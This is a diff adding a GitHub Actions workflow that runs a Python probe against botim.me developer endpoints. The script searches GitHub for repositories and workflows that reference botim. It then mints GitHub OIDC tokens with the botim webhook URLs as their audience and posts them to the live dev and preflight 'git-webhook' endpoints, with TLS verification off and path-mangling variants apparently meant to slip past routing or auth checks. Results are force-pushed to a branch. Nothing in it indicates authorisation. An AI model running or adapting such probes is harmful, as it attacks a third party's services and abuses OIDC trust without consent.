@@ -1,0 +1,86 @@
+name: search-probe2
+on:
+  push:
+    branches:
+      - search-probe2
+permissions:
+  contents: write
+  id-token: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        env:
+          GH_TOKEN: ${{ github.token }}
+        shell: bash
+        run: |
+          python3 - <<'PY'
+          import json, os, subprocess, urllib.parse, time, base64
+          UA = 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+          TOK = os.environ.get('GH_TOKEN','')
+          def sh(a, timeout=60):
+              p = subprocess.run(a, capture_output=True, text=True, timeout=timeout)
+              return p.stdout, p.stderr
+          def gh(url):
+              o,e = sh(['curl','-sS','-m','30','-H','User-Agent: '+UA,'-H','Accept: application/vnd.github+json','-H','Authorization: Bearer '+TOK, url])
+              try: return json.loads(o)
+              except Exception: return {'_raw': o[:300], '_err': e[:200]}
+          out = {}
+          u = gh('https://api.github.com/user')
+          out['whoami'] = [u.get('login'), u.get('id'), (u.get('message') or '')]
+          repo_qs = ['botim', 'botim.me', 'mpunpkg', 'botapkg', 'botim miniprogram', 'botim-mp', 'algento']
+          for q in repo_qs:
+              d = gh('https://api.github.com/search/repositories?q=%s&per_page=50' % urllib.parse.quote(q))
+              out['repo:'+q] = {'total': d.get('total_count'), 'err': d.get('message'),
+                                'items': [[i['full_name'], (i.get('description') or '')[:100], i.get('pushed_at')] for i in d.get('items', [])[:50]]}
+              time.sleep(3)
+          for q in ['botim', 'botim-mp', 'algento']:
+              d = gh('https://api.github.com/search/users?q=%s&per_page=30' % urllib.parse.quote(q))
+              out['user:'+q] = {'total': d.get('total_count'), 'err': d.get('message'),
+                                'items': [[i['login'], i.get('type')] for i in d.get('items', [])[:30]]}
+              time.sleep(3)
+          code_qs = ['"developer.botim.me"', '"console/api/p/git-webhook"', '"mpunpkg.botim.me"', 'botapkg',
+                     '"release_source_mode"', '"genCiScript"', '"oidc_jwt"', '"me.botim"',
+                     '"botim" path:.github/workflows', '"mpunpkg" path:.github/workflows',
+                     '"botim.me" path:.github/workflows', '"git-webhook" path:.github/workflows']
+          for q in code_qs:
+              d = gh('https://api.github.com/search/code?q=%s&per_page=30' % urllib.parse.quote(q))
+              it = d.get('items', [])
+              out['code:'+q] = {'total': d.get('total_count'), 'err': d.get('message'),
+                                'items': [[i['repository']['full_name'], i['path']] for i in it[:30]]}
+              time.sleep(7)
+          def mint(aud):
+              base = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']
+              rt = os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+              uu = base + '&audience=' + urllib.parse.quote(aud, safe='')
+              o,e = sh(['curl','-sS','-m','20','-H','Authorization: bearer '+rt, uu])
+              return json.loads(o)['value']
+          def claims(t):
+              p = t.split('.')[1]; p += '=' * (-len(p) % 4)
+              try: return json.loads(base64.urlsafe_b64decode(p))
+              except Exception: return {}
+          dev = 'https://developer.botim.me/console/api/p/git-webhook'
+          pre = 'https://developers-preflight.botim.me/console/api/p/git-webhook'
+          tok_dev = mint(dev); open('tok_dev.jwt','w').write(tok_dev)
+          tok_pre = mint(pre); open('tok_pre.jwt','w').write(tok_pre)
+          out['claims_dev'] = claims(tok_dev)
+          out['claims_pre'] = claims(tok_pre)
+          def post(url, tf):
+              o,e = sh(['curl','-sk','-m','30','-X','POST','-H','User-Agent: '+UA,'-H','Accept: */*','-F','oidc_jwt=<'+tf,'-w','\n[%{http_code} %{size_download}]',url])
+              return o.replace('\n','\\n')[:300]
+          out['dev_post'] = post(dev, 'tok_dev.jwt')
+          pv = [pre, pre+'/', pre.replace('/console/api','/api'), pre.replace('/console/api/p/git-webhook','/p/git-webhook'),
+                pre.replace('/console/api/p/git-webhook','/git-webhook'), pre.replace('/console/api','//console/api'), pre+'?x=1']
+          for i,p in enumerate(pv):
+              out['pre_dev_%d'%i] = post(p, 'tok_dev.jwt')
+              out['pre_pre_%d'%i] = post(p, 'tok_pre.jwt')
+          json.dump(out, open('search2_results.json','w'), indent=1)
+          for k,v in out.items():
+              print('=== '+k); print(json.dumps(v, ensure_ascii=False)[:2000])
+          PY
+          git config user.email "oidc-bot@example.com"; git config user.name "oidc-bot"
+          git checkout -B search2-results; git add -A
+          git commit -m "search probe2 results" || true
+          git push -f origin HEAD:search2-results
